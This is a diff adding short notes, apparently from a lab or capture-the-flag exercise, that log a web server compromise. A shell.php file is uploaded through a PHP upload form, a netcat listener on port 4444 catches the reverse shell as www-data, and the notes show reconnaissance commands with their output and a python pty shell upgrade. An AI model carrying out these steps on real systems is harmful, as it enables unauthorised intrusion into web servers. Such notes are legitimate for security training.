@@ -1,0 +1,27 @@
+after going to php upload section we uploaded shell.php
+before we already did 
+nc -lvnp port 
+
+[listener@attacker ~]$ nc -lvnp 4444
+listening on [any] 4444 ...
+connect from ip
+Connection received on ip 
+# sockets got initial acces
+$ whoami
+www-data
+$ id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+$ pwd
+/var/www/html
+$ uname -a
+Linux victim-host 5.15.0-1027-gcp #1 SMP Fri Mar 1 12:34:56 UTC 2024 x86_64 GNU/Linux
+$ hostname
+victim-host
+$ ps aux | head -n 6
+USER       PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND
+root         1  0.0  0.1 169084  7180 ?        Ss   09:00   0:01 /sbin/init
+www-data   234  0.0  0.2  25624  9328 ?        S    09:10   0:00 apache2 -k start
+...
+# trying to get proper tty 
+$ python3 -c 'import pty; pty.spawn("/bin/bash")'
+www-data@victim-host:/var/www/html$
